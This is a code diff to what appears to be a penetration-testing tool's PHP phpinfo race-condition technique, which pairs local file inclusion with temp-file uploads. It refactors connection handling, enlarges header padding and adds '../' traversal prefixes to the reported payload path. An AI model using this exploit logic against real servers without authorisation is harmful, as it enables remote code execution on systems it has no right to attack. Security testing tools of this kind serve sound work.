@@ -9,7 +9,7 @@ import threading
 import time
 from lib.techniques.base import BaseTechnique, Finding
 from lib.target import ParsedURL
-from lib.connection import SSL_CONTEXT
+from lib.connection import SSL_CONTEXT, create_socket
 from lib.phpinfo_utils import fetch_phpinfo, extract_phpinfo_value
 from lib.logger import random_string, ask_question
 
@@ -34,7 +34,7 @@ class RaceConditionTechnique(BaseTechnique):
     DUMMY_SIZE = 100
     POST_PADDING_FIELDS = 0
     POST_PADDING_SIZE = 500
-    HEADER_PADDING = 4000
+    HEADER_PADDING = 8000
     MAX_ATTEMPTS = 1000
     LFI_THREADS = 5
     LFI_THREADS_FLOOD = 10
@@ -182,7 +182,12 @@ class RaceConditionTechnique(BaseTechnique):
             return None
         self.logger.debug(f"tmp_name offset: {offset}")
         if tmp_dir:
-            self.logger.info(f"trying temp directory: {tmp_dir}")
+            if cfg.found_move and not cfg.found_absolute:
+                rel = re.sub(r'^[A-Za-z]:[\\/]', '', tmp_dir).lstrip('/')
+                display_dir = '../' * cfg.found_move + rel
+            else:
+                display_dir = tmp_dir
+            self.logger.info(f"trying temp directory: {display_dir}")
 
         if cfg.os_type == 'windows' and cfg.race_count <= 1000:
             self.logger.warning(
@@ -284,9 +289,10 @@ class RaceConditionTechnique(BaseTechnique):
         of the temporary file path, or None if not found.
         """
         try:
-            conn = socket.create_connection(
-                (parsed.domain, parsed.port),
-                timeout=self.config.timeout)
+            conn = create_socket(
+                parsed.domain, parsed.port,
+                timeout=self.config.timeout,
+                target_is_ssl=(parsed.protocol == 'https'))
             if parsed.protocol == 'https':
                 conn = SSL_CONTEXT.wrap_socket(
                     conn, server_hostname=parsed.domain)
@@ -347,11 +353,10 @@ class RaceConditionTechnique(BaseTechnique):
         target = cfg.target.parsed_url
 
         try:
-            phpinfo_sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-            phpinfo_sock.settimeout(cfg.timeout)
-            phpinfo_sock.setsockopt(
-                socket.SOL_SOCKET, socket.SO_RCVBUF, 1024)
-            phpinfo_sock.connect((parsed.domain, parsed.port))
+            phpinfo_sock = create_socket(
+                parsed.domain, parsed.port,
+                timeout=cfg.timeout, rcvbuf=1024,
+                target_is_ssl=(parsed.protocol == 'https'))
             phpinfo_conn = phpinfo_sock
             if parsed.protocol == 'https':
                 phpinfo_conn = SSL_CONTEXT.wrap_socket(
@@ -384,9 +389,10 @@ class RaceConditionTechnique(BaseTechnique):
 
             for _ in range(self.LFI_THREADS):
                 try:
-                    s = socket.create_connection(
-                        (target.domain, target.port),
-                        timeout=cfg.timeout)
+                    s = create_socket(
+                        target.domain, target.port,
+                        timeout=cfg.timeout,
+                        target_is_ssl=(target.protocol == 'https'))
                     if target.protocol == 'https':
                         s = SSL_CONTEXT.wrap_socket(
                             s, server_hostname=target.domain)
@@ -431,9 +437,10 @@ class RaceConditionTechnique(BaseTechnique):
         try:
             for _ in range(self.LFI_THREADS_FLOOD):
                 try:
-                    s = socket.create_connection(
-                        (target.domain, target.port),
-                        timeout=cfg.timeout)
+                    s = create_socket(
+                        target.domain, target.port,
+                        timeout=cfg.timeout,
+                        target_is_ssl=(target.protocol == 'https'))
                     if target.protocol == 'https':
                         s = SSL_CONTEXT.wrap_socket(
                             s, server_hostname=target.domain)
@@ -444,9 +451,10 @@ class RaceConditionTechnique(BaseTechnique):
                 return None
 
             try:
-                phpinfo_sock = socket.create_connection(
-                    (parsed.domain, parsed.port),
-                    timeout=cfg.timeout)
+                phpinfo_sock = create_socket(
+                    parsed.domain, parsed.port,
+                    timeout=cfg.timeout,
+                    target_is_ssl=(parsed.protocol == 'https'))
                 phpinfo_conn = phpinfo_sock
                 if parsed.protocol == 'https':
                     phpinfo_conn = SSL_CONTEXT.wrap_socket(
@@ -519,9 +527,10 @@ class RaceConditionTechnique(BaseTechnique):
             lfi_count = self.LFI_THREADS_FLOOD
             for _ in range(lfi_count):
                 try:
-                    s = socket.create_connection(
-                        (target.domain, target.port),
-                        timeout=cfg.timeout)
+                    s = create_socket(
+                        target.domain, target.port,
+                        timeout=cfg.timeout,
+                        target_is_ssl=(target.protocol == 'https'))
                     if target.protocol == 'https':
                         s = SSL_CONTEXT.wrap_socket(
                             s, server_hostname=target.domain)
@@ -533,9 +542,10 @@ class RaceConditionTechnique(BaseTechnique):
 
             for _ in range(flood_count):
                 try:
-                    s = socket.create_connection(
-                        (parsed.domain, parsed.port),
-                        timeout=cfg.timeout)
+                    s = create_socket(
+                        parsed.domain, parsed.port,
+                        timeout=cfg.timeout,
+                        target_is_ssl=(parsed.protocol == 'https'))
                     if parsed.protocol == 'https':
                         s = SSL_CONTEXT.wrap_socket(
                             s, server_hostname=parsed.domain)
@@ -544,9 +554,10 @@ class RaceConditionTechnique(BaseTechnique):
                     pass
 
             try:
-                phpinfo_sock = socket.create_connection(
-                    (parsed.domain, parsed.port),
-                    timeout=cfg.timeout)
+                phpinfo_sock = create_socket(
+                    parsed.domain, parsed.port,
+                    timeout=cfg.timeout,
+                    target_is_ssl=(parsed.protocol == 'https'))
                 phpinfo_conn = phpinfo_sock
                 if parsed.protocol == 'https':
                     phpinfo_conn = SSL_CONTEXT.wrap_socket(
@@ -634,8 +645,9 @@ class RaceConditionTechnique(BaseTechnique):
         # --- calibrate: get current temp file hex ---
         cal_conn = None
         try:
-            cal_conn = socket.create_connection(
-                (parsed.domain, parsed.port), timeout=cfg.timeout)
+            cal_conn = create_socket(
+                parsed.domain, parsed.port, timeout=cfg.timeout,
+                target_is_ssl=(parsed.protocol == 'https'))
             if parsed.protocol == 'https':
                 cal_conn = SSL_CONTEXT.wrap_socket(
                     cal_conn, server_hostname=parsed.domain)
@@ -668,9 +680,10 @@ class RaceConditionTechnique(BaseTechnique):
         try:
             for _ in range(flood_count):
                 try:
-                    s = socket.create_connection(
-                        (parsed.domain, parsed.port),
-                        timeout=cfg.timeout)
+                    s = create_socket(
+                        parsed.domain, parsed.port,
+                        timeout=cfg.timeout,
+                        target_is_ssl=(parsed.protocol == 'https'))
                     if parsed.protocol == 'https':
                         s = SSL_CONTEXT.wrap_socket(
                             s, server_hostname=parsed.domain)
@@ -715,9 +728,10 @@ class RaceConditionTechnique(BaseTechnique):
                 if win_event.is_set():
                     return
                 try:
-                    s = socket.create_connection(
-                        (target.domain, target.port),
-                        timeout=8)
+                    s = create_socket(
+                        target.domain, target.port,
+                        timeout=8,
+                        target_is_ssl=(target.protocol == 'https'))
                     if target.protocol == 'https':
                         s = SSL_CONTEXT.wrap_socket(
                             s, server_hostname=target.domain)
@@ -771,11 +785,15 @@ class RaceConditionTechnique(BaseTechnique):
                 th.join(timeout=15)
 
             if win_event.is_set():
+                name = win_name[0] or ''
+                if name and cfg.found_move and not cfg.found_absolute:
+                    rel = re.sub(r'^[A-Za-z]:[\\/]', '', name).lstrip('/')
+                    name = '../' * cfg.found_move + rel
                 return Finding(
                     http_method=http_method,
                     param_name=param_name,
                     technique_type='phpinfo race condition',
-                    payload=win_name[0] or '',
+                    payload=name,
                     move=0,
                 )
             return None
